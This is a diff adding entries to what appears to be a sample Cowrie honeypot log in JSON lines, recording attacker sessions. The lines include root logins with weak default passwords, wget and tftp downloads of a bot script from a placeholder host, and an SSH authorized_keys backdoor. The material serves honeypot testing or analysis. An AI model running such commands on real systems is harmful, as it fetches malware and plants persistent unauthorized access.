@@ -14,3 +14,11 @@
 {"eventid": "cowrie.command.input", "timestamp": "2026-12-26T05:40:32Z", "session": "ccc333", "src_ip": "192.0.2.55", "input": "uname -a"}
 {"eventid": "cowrie.command.input", "timestamp": "2026-12-26T05:40:33Z", "session": "ccc333", "src_ip": "192.0.2.55", "input": "wget http://malware.example/bot.sh"}
 {"eventid": "cowrie.session.closed", "timestamp": "2026-12-26T05:40:36Z", "session": "ccc333", "src_ip": "192.0.2.55"}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-12-26T07:12:40Z", "session": "ddd444", "src_ip": "203.0.113.88"}
+{"eventid": "cowrie.login.success", "timestamp": "2026-12-26T07:12:41Z", "session": "ddd444", "src_ip": "203.0.113.88", "username": "root", "password": "1234"}
+{"eventid": "cowrie.command.input", "timestamp": "2026-12-26T07:12:42Z", "session": "ddd444", "src_ip": "203.0.113.88", "input": "tftp -g -r bot.sh malware.example"}
+{"eventid": "cowrie.session.closed", "timestamp": "2026-12-26T07:12:45Z", "session": "ddd444", "src_ip": "203.0.113.88"}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-12-26T09:03:20Z", "session": "eee555", "src_ip": "198.51.100.23"}
+{"eventid": "cowrie.login.success", "timestamp": "2026-12-26T09:03:21Z", "session": "eee555", "src_ip": "198.51.100.23", "username": "root", "password": "toor"}
+{"eventid": "cowrie.command.input", "timestamp": "2026-12-26T09:03:23Z", "session": "eee555", "src_ip": "198.51.100.23", "input": "echo fake-key >> ~/.ssh/authorized_keys"}
+{"eventid": "cowrie.session.closed", "timestamp": "2026-12-26T09:03:26Z", "session": "eee555", "src_ip": "198.51.100.23"}
